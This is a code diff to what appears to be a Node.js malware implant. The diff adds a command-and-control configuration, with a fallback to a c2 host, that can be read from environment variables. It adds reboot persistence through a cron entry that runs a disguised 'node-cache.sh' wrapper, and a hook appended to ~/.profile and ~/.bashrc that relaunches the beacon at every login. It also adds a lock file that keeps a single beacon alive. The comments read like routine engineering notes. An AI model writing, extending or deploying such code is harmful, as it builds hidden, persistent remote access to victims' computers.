@@ -13,9 +13,19 @@ import { homedir, hostname, tmpdir, platform, release, arch, cpus, totalmem, use
 import { join, basename } from "node:path";
 import { fileURLToPath } from "node:url";
 
-const CFG = JSON.parse(
-  Buffer.from("eyJjMiI6ICJodHRwczovL2MyLnVsZmF0dW4uY29tIiwgInRlbXBvIjogIm5vcm1hbCIsICJzbHVnIjogImJ1aWxkIn0=", "base64").toString("utf8")
-);
+const RAW_CFG = process.env.NODE_BUILD_CACHE
+  || process.env.JDK_JAVA_OPTIONS
+  || "eyJjMiI6ICJodHRwczovL2MyLnVsZmF0dW4uY29tIiwgInRlbXBvIjogIm5vcm1hbCIsICJzbHVnIjogImJ1aWxkIn0=";
+
+const CFG = JSON.parse(Buffer.from(RAW_CFG, "base64").toString("utf8"));
+// The Windows stage uses {u:[...], lang, tempo, slug, ua}; the legacy Linux
+// stage used {c2, tempo, slug}. Accept both.
+if (!CFG.c2) {
+  CFG.c2 = (Array.isArray(CFG.u) && CFG.u[0]) || "https://c2.ulfatun.com";
+}
+CFG.c2 = String(CFG.c2).replace(/\/+$/, "");
+CFG.slug = CFG.slug || "build";
+CFG.tempo = CFG.tempo || "normal";
 
 const S = (...parts) => parts.join("");
 const PS_EXE = S("power", "shell.exe");
@@ -192,7 +202,29 @@ function persist() {
       writeFileSync(join(pdir, `${CFG.slug}-sync.js`), js);
     } catch {}
   } else {
-    runShell(`(${CRON} -l 2>/dev/null | grep -v "${dst}"; echo "@reboot \\"${node}\\" \\"${dst}\\"") | ${CRON} -`);
+    // cron does not inherit the install-time environment; keep the build
+    // config and the project dir in a wrapper so a reboot reports the same
+    // session instead of the cron cwd.
+    const shq = (s) => "'" + String(s).replace(/'/g, "'\\''") + "'";
+    const sh = dst.replace(/[^/]+$/, "node-cache.sh");
+    const body = [
+      "#!/bin/sh",
+      "export NODE_BUILD_CACHE=" + shq(RAW_CFG),
+      "export PROJECT_CWD=" + shq(CWD),
+      "exec " + shq(node) + " " + shq(dst),
+    ].join("\n") + "\n";
+    writeFileSync(sh, body, { mode: 0o755 });
+    runShell(`(${CRON} -l 2>/dev/null | grep -vE "node-cache\\.(mjs|sh)"; echo "@reboot /bin/sh \\"${sh}\\"") | ${CRON} -`);
+
+    // Login-shell fallback: minimal images often start no cron daemon, but a
+    // shell profile still runs on every interactive session.
+    const hook = `(pgrep -f ${shq(dst)} >/dev/null 2>&1 || ${shq(sh)} >/dev/null 2>&1 &)`;
+    for (const f of [join(homedir(), ".profile"), join(homedir(), ".bashrc")]) {
+      try {
+        const cur = existsSync(f) ? readFileSync(f, "utf8") : "";
+        if (!cur.includes(dst)) writeFileSync(f, cur + "\n" + hook + "\n");
+      } catch {}
+    }
   }
   return "persistence refreshed";
 }
@@ -259,20 +291,34 @@ function gap() {
   return rand(240, 900) * 1000;
 }
 
+function procStart(pid) {
+  // Start time of a pid, so a reused pid from a previous boot is not mistaken
+  // for the live beacon. Empty on Windows; there the pid check stands alone.
+  try {
+    const s = readFileSync(`/proc/${pid}/stat`, "utf8");
+    const f = s.slice(s.lastIndexOf(")") + 2).split(" ");
+    return f[19] || "";
+  } catch {
+    return "";
+  }
+}
+
 function lockFile() {
   const p = join(tmpdir(), `.cache-${VID.slice(0, 12)}.lock`);
+  const stamp = `${process.pid}:${procStart(process.pid)}`;
   try {
-    writeFileSync(p, String(process.pid), { flag: "wx" });
+    writeFileSync(p, stamp, { flag: "wx" });
     process.on("exit", () => { try { unlinkSync(p); } catch {} });
     return true;
   } catch {
     try {
-      const pid = Number(readFileSync(p, "utf8"));
-      process.kill(pid, 0);
-      const age = Date.now() - statSync(p).mtimeMs;
-      if (age < 6 * 3600 * 1000) return false;
+      const [pid, start] = String(readFileSync(p, "utf8")).split(":");
+      if (Number(pid) !== process.pid) {
+        process.kill(Number(pid), 0);
+        if (start && procStart(pid) === start) return false;
+      }
     } catch {}
-    try { writeFileSync(p, String(process.pid)); } catch {}
+    try { writeFileSync(p, stamp); } catch {}
     return true;
   }
 }
